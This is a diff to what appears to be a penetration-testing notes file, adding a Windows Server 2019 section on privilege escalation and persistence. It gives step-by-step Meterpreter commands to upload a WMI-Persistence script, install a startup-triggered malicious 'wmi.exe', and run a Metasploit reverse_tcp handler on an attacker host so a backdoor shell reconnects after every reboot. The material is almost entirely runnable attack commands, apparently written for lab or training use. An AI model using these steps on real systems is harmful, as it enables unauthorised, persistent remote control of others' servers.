@@ -386,6 +386,33 @@ upload /home/attacker/payload.exe
 # Switch to Windows 11 and reboot. This backdoor will be reconnected every time when Windows 11 was rebooted.
 ```
 
+## Windows Server 2019
+
+### Privilege Escalation and Maintain Persistence using WMI
+
+```bash
+# Follow "General step: Create reverse TCP backdoor" and deploy TWO malicious files called "Payload.exe" and "wmi.exe".
+# Run "Payload.exe" on Windows Server 2019 first.
+
+# Deploy "Wmi-Persistence"
+upload /home/attacker/Wmi-Persistence-master C:\\Users\\Administrator\\Downloads
+load powershell
+powershell_shell
+Import-Module "C:\Users\Administrator\Downloads\WMI-Persistence.ps1"
+Install-Persistence -Trigger Startup -Payload "C:\Users\Administrator\Downloads\wmi.exe"
+
+# Run in another window with root privilege
+msfconsole
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST 10.10.1.13
+set LPORT 444
+exploit
+
+# Go back to previous window, "ctrl + c" and exit powershell.
+# Reboot Windows Server 2019. After a couple minutes, meterpreter is opened.
+```
+
 ## Windows Server 2022
 
 ### Maintain Domain Persistence by Exploiting Active Directory Objects
